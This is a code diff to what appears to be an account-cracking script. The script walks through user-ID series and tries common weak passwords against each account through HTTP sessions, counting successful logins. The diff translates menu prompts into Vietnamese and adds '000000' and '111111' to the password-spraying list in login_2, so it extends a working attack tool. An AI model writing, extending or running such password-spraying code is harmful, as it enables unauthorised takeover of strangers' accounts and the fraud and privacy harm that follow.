@@ -177,7 +177,7 @@ def BNG_71_():
     ____banner____()
     print('       \x1b[38;5;196m(\x1b[1;37mA\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;46mOLD CLONE')
     linex()
-    __Jihad__ = input(f"       \x1b[38;5;41mCHOICE  {W}: {Y}")
+    __Jihad__ = input(f"       \x1b[38;5;41mLựa Chọn  {W}: {Y}")
     if __Jihad__ in ('A', 'a', '01', '1'):
         old_clone()
     else:
@@ -186,7 +186,7 @@ def BNG_71_():
 
 def old_clone():
     ____banner____()
-    print('       \x1b[38;5;196m(\x1b[1;37mA\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;49mALL SERIES')
+    print('       \x1b[38;5;196m(\x1b[1;37mA\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;49mTất Cả SERIES')
     linex()
     print('       \x1b[38;5;196m(\x1b[1;37mB\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;49m100003/4 SERIES')
     linex()
@@ -326,7 +326,7 @@ def login_1(uid):
 def login_2(uid):
     global loop
     sys.stdout.write(f"\r\r\x1b[1;37m\x1b[38;5;196m+\x1b[1;37m(AHB-M2)\x1b[38;5;196m(\x1b[38;5;192m{loop}\x1b[38;5;196m)\x1b[1;37m(OK)\x1b[38;5;196m(\x1b[38;5;192m{len(oks)}\x1b[38;5;196m)")
-    for pw in ('123456', '123123', '1234567', '12345678', '123456789'):
+    for pw in ('123456', '123123', '1234567', '12345678', '123456789', '000000', '111111'):
         try:
             with requests.Session() as session:
                 headers = {
